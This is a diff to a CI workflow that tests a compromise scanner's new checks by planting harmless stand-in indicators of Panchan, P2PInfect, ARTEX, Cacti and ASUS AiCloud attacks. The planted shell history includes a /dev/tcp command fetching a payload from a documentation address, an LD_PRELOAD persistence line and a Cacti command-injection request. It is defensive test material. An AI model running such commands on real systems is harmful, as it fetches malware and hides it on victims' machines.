@@ -12,14 +12,34 @@ jobs:
   windows:
     runs-on: windows-latest
     timeout-minutes: 15
+    env:
+      # One line per 1.4.0 finding the planted conditions must produce, and a clean machine must not.
+      NEW_CHECKS_WIN: |
+        ASUS-AiCloud (
+        CVE-2024-29895 (Cacti
+        carry marks of ARTEX
+        different addresses were served at least one of these files
+        requests for /gcpkey.json with success
+        A firewall rule is named "Microsoft Sync"
+        were run here. The AI agent that named itself ARTEX
     steps:
       - uses: actions/checkout@v4
-      - name: Test conditions
+      - name: Lists
         shell: powershell
         run: |
           New-Item -ItemType Directory -Force off | Out-Null
           Invoke-WebRequest https://cybersecurity.acidripp.com/feed/toolkit/indicators.tsv -OutFile off/indicators.tsv -UseBasicParsing
           Invoke-WebRequest https://cybersecurity.acidripp.com/feed/block/standard.plain -OutFile off/addresses.txt -UseBasicParsing
+      - name: Clean machine, no 1.4.0 finding
+        shell: powershell
+        run: |
+          $out = powershell -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off -NoReport
+          $hit = @($env:NEW_CHECKS_WIN -split "`n" | Where-Object { $_ } | Where-Object { $out -match [Regex]::Escape($_) })
+          if ($hit.Count) { Write-Host "Found on a clean machine: $($hit -join ' | ')"; exit 1 }
+          exit 0
+      - name: Test conditions
+        shell: powershell
+        run: |
           $a = (Get-Content off/addresses.txt | Select-Object -First 1)
           New-Item -ItemType Directory -Force C:\inetpub\wwwroot\shop\public, C:\inetpub\logs\LogFiles\W3SVC1 | Out-Null
           Set-Content C:\inetpub\wwwroot\.env "DB_PASSWORD=x"
@@ -44,6 +64,18 @@ jobs:
           Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log "2026-12-07 19:00:37 10.0.0.1 GET /xmlrpc.php - 443 - 203.0.113.9 WP-Extra/1.2 - 405 0 0 5"
           Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log "2026-12-07 19:00:43 10.0.0.1 POST /wp-json/wp/v2/users/1/application-passwords - 443 - 203.0.113.9 WP-Extra/1.2 - 201 0 0 5"
           Add-Content C:\Windows\System32\drivers\etc\hosts "0.0.0.0 order.cozykoala.st`n203.0.113.99 street.cozykoala.st"
+          # 1.4.0: log lines of the ASUS AiCloud chain, Cacti, ARTEX and a secret-file sweep (documentation addresses), a firewall
+          # rule with P2PInfect's name for a program that does not exist, and an end-of-output marker in a PowerShell history.
+          @("2026-12-11 19:54:17 10.0.0.1 SETROOTCERTIFICATE /favicon.ico/ - 9443 - 203.0.113.10 - - 200 0 0 5",
+            "2026-12-11 19:54:19 10.0.0.1 APPLYAPP /favicon.ico/ - 9443 - 203.0.113.10 - - 200 0 0 5",
+            "2026-12-09 12:28:31 10.0.0.1 GET /cacti/cmd_realtime.php 1+1&&id+1+1+1 443 - 192.0.2.30 x - 200 0 0 5",
+            "2026-12-09 05:11:38 10.0.0.1 GET /.git/artex_probe_9f3a1c - 443 - 192.0.2.31 Mozilla/5.0+(compatible;+ARTEX-recon/1.0) - 404 0 0 5",
+            "2026-12-11 02:14:00 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.41 Mozilla/5.0 - 200 0 0 5",
+            "2026-12-11 02:14:02 10.0.0.1 GET /gcpkey.json - 443 - 198.51.100.42 Mozilla/5.0 - 200 0 0 5") | Add-Content C:\inetpub\logs\LogFiles\W3SVC1\u_ex261201.log
+          New-NetFirewallRule -DisplayName "Microsoft Sync" -Direction Inbound -Action Allow -Protocol TCP -LocalPort 60105 -Program "C:\Users\Public\stand-in.exe" | Out-Null
+          $h = Join-Path $env:APPDATA "Microsoft\Windows\PowerShell\PSReadLine"
+          New-Item -ItemType Directory -Force $h | Out-Null
+          Add-Content (Join-Path $h "ConsoleHost_history.txt") "id; echo ___DONE_146227___"
       - name: Windows PowerShell 5.1, as the page's command runs it
         shell: powershell
         run: powershell -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off
@@ -73,6 +105,13 @@ jobs:
           $l.Stop()
           if (-not ($out -match [Regex]::Escape("Port 31845 is listening"))) { Write-Host "Missing: Port 31845 is listening"; exit 1 }
           exit 0
+      - name: 1.4.0 checks fire
+        shell: powershell
+        run: |
+          $out = powershell -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off -NoReport
+          $miss = @($env:NEW_CHECKS_WIN -split "`n" | Where-Object { $_ } | Where-Object { -not ($out -match [Regex]::Escape($_)) })
+          if ($miss.Count) { Write-Host "Missing: $($miss -join ' | ')"; exit 1 }
+          exit 0
       - name: PowerShell 7
         shell: pwsh
         run: ./scanners/acidripp-scan.ps1 -Offline off -NoReport
@@ -96,6 +135,34 @@ jobs:
         os: [ubuntu-latest, macos-latest]
     runs-on: ${{ matrix.os }}
     timeout-minutes: 10
+    env:
+      # One line per 1.4.0 finding the planted conditions must produce on both systems, and a clean machine must not.
+      NEW_CHECKS: |
+        Panchan, the SSH worm and miner we caught on 8 and 10 December, settles under this name
+        is a program named sshd in a hidden folder named with a long number
+        Port 1919 accepts connections
+        sshd was started here from a hidden folder
+        preloads libs.so.1 (LD_PRELOAD)
+        next to a signature file with this name
+        P2PInfect's commands were run here
+        /etc/cert.pem.1 holds a shell script
+        ASUS-AiCloud (
+        the ActiveMQ exploit CVE-2023-46604
+        SPIDER_NAME=selfrep was typed or run here
+        carry marks of ARTEX
+        were run here. The AI agent that named itself ARTEX
+        different addresses were served at least one of these files
+        requests for /gcpkey.json with success
+        CVE-2024-29895 (Cacti
+        successful requests call a PHP file with ?k=
+      # Linux only: /bin, /usr/bin, /lib and /dev cannot take files on macOS, and macOS has no /proc to read processes from.
+      NEW_CHECKS_LINUX: |
+        P2PInfect's firewall script renames wget to wgbtx
+        P2PInfect's hiding library has this name
+        is named sshd but runs
+        the way P2PInfect starts itself with its list
+        carries the setting SPIDER_NAME
+        The firewall accepts Redis (port 6379) from a few single addresses
     steps:
       - uses: actions/checkout@v4
       - name: Test conditions
@@ -103,6 +170,14 @@ jobs:
           mkdir -p off
           curl -fsS -o off/indicators.tsv https://cybersecurity.acidripp.com/feed/toolkit/indicators.tsv
           curl -fsS -o off/addresses.txt https://cybersecurity.acidripp.com/feed/block/standard.plain
+      - name: Clean machine, no 1.4.0 finding
+        run: |
+          out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
+          printf '%s\n%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" | while IFS= read -r n; do
+            [ -n "$n" ] || continue
+            printf '%s' "$out" | grep -q -F -- "$n" && { echo "Found on a clean machine: $n"; exit 1; }
+            true
+          done
       - name: Planted conditions
         run: |
           echo "0.0.0.0 order.cozykoala.st" | sudo tee -a /etc/hosts
@@ -121,6 +196,31 @@ jobs:
           printf '%s\n' '203.0.113.9 - - [07/Dec/2026:19:00:37 +0000] "GET /xmlrpc.php HTTP/1.1" 405 42 "-" "WP-Extra/1.2"' \
             '203.0.113.9 - - [07/Dec/2026:19:00:43 +0000] "POST /wp-json/wp/v2/users/1/application-passwords HTTP/1.1" 201 300 "-" "WP-Extra/1.2"' | sudo tee -a /var/log/nginx/access.log >/dev/null
           sudo touch /var/tmp/.a4m2 /tmp/.a4m2.31845.pid
+          # 1.4.0: Panchan, P2PInfect, spider, ARTEX, secret-file sweeps and Cacti. Text files, log lines with documentation
+          # addresses, and (Linux) a copy of /bin/sleep under the name sshd; nothing malicious is downloaded or run.
+          sudo mkdir -p /tmp/.jpecggmkwmcssjj /var/log/activemq "$HOME/.5275197745370125703"
+          printf '\177ELF stand-in, not a program\n' > "$HOME/.5275197745370125703/sshd"
+          printf 'export LD_PRELOAD=$HOME/.lib/libs.so.1\n' >> "$HOME/.bashrc"
+          printf 'stand-in\n' > /tmp/linux; printf 'stand-in\n' > /tmp/linux_sign
+          printf '#!/bin/sh\necho stand-in\n' | sudo tee /etc/cert.pem.1 >/dev/null
+          printf '%s\n' "id; echo ___DONE_146227___" \
+            "nohup \$SHELL -c \"exec 6<>/dev/tcp/198.51.100.20/7342 && echo -n 'GET /linux' >&6\" &" \
+            "chmod +x ./.5275197745370125703/sshd;nohup ./.5275197745370125703/sshd  &" \
+            "cd /dev; SPIDER_NAME=selfrep /dev/.sp" >> "$HOME/.bash_history"
+          printf '%s\n' '203.0.113.10 - - [11/Dec/2026:19:54:17 +0000] "SETROOTCERTIFICATE /favicon.ico/ HTTP/1.0" 200 12 "-" "-"' \
+            '203.0.113.10 - - [11/Dec/2026:19:54:19 +0000] "APPLYAPP /favicon.ico/ HTTP/1.0" 200 12 "-" "-"' \
+            '192.0.2.30 - - [09/Dec/2026:12:28:31 +0000] "GET /cacti/cmd_realtime.php?1+1&&id+1+1+1 HTTP/1.1" 200 40 "-" "x"' \
+            '192.0.2.31 - - [09/Dec/2026:05:11:38 +0000] "GET /.git/artex_probe_9f3a1c HTTP/1.1" 404 10 "-" "Mozilla/5.0 (compatible; ARTEX-recon/1.0)"' \
+            '198.51.100.41 - - [11/Dec/2026:02:14:00 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "Mozilla/5.0"' \
+            '198.51.100.42 - - [11/Dec/2026:02:14:02 +0000] "GET /gcpkey.json HTTP/1.1" 200 300 "-" "python-requests/2.32.5"' \
+            '192.0.2.33 - - [06/Dec/2026:10:00:00 +0000] "GET /wp-content/x.php?k=0123456789abcdef HTTP/1.1" 200 10 "-" "x"' | sudo tee -a /var/log/nginx/access.log >/dev/null
+          echo '2026-12-03 04:08:38 WARN | ClassPathXmlApplicationContext http://198.51.100.7:48180/poc.xml' | sudo tee -a /var/log/activemq/activemq.log >/dev/null
+          if [ "$(uname)" = Linux ]; then
+            printf 'stand-in\n' | sudo tee /bin/systemd-worker /usr/bin/wgbtx /lib/libs.so.1 >/dev/null
+            sudo touch /dev/.sp
+            sudo iptables -A INPUT -s 192.0.2.10/32 -p tcp --dport 6379 -j ACCEPT
+            sudo iptables -A INPUT -p tcp --dport 6379 -j DROP
+          fi
           # Linux: a stopped container with the plant's name (created, never started).
           if [ "$(uname)" = Linux ] && command -v docker >/dev/null; then docker create --name a4-31845 busybox:latest true || echo "no stand-in container"; fi
       - name: Without administrator rights
@@ -149,6 +249,27 @@ jobs:
           printf '%s' "$out" | grep -E 'a4m|31845|proxy plant' || true
           echo "$need" | tr '|' '\n' | while IFS= read -r n; do
             printf '%s' "$out" | grep -q -F "$n" || { echo "Missing: $n"; exit 1; }
+          done
+      - name: 1.4.0 checks fire
+        run: |
+          # Harmless stand-ins for the processes: a listener on Panchan's peer port and, on Linux, sleep started from a
+          # hidden folder under the name sshd, a copy of bash in /tmp with one long argument, and sleep with SPIDER_NAME set.
+          python3 -m http.server 1919 >/dev/null 2>&1 &
+          need="$NEW_CHECKS"
+          if [ "$(uname)" = Linux ]; then
+            mkdir -p "$HOME/.2369199732800247336" && cp /bin/sleep "$HOME/.2369199732800247336/sshd"
+            bash -c 'cd "$HOME/.2369199732800247336" && exec -a sleep ./sshd 300' &
+            cp /bin/bash /tmp/gyoYTOq7g0
+            /tmp/gyoYTOq7g0 -c 'sleep 300; :' "$(head -c 600 /dev/zero | tr '\0' A)" &
+            SPIDER_NAME=selfrep bash -c 'exec -a sleep sleep 300' &
+            need="$(printf '%s\n%s' "$NEW_CHECKS" "$NEW_CHECKS_LINUX")"
+          fi
+          sleep 2
+          out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
+          printf '%s\n' "$out" | sed -n '/== 8\./,/== 11\./p'
+          printf '%s\n' "$need" | while IFS= read -r n; do
+            [ -n "$n" ] || continue
+            printf '%s' "$out" | grep -q -F -- "$n" || { echo "Missing: $n"; exit 1; }
           done
       - name: Report file written
         run: ls -l acidripp-scan-report-*.txt
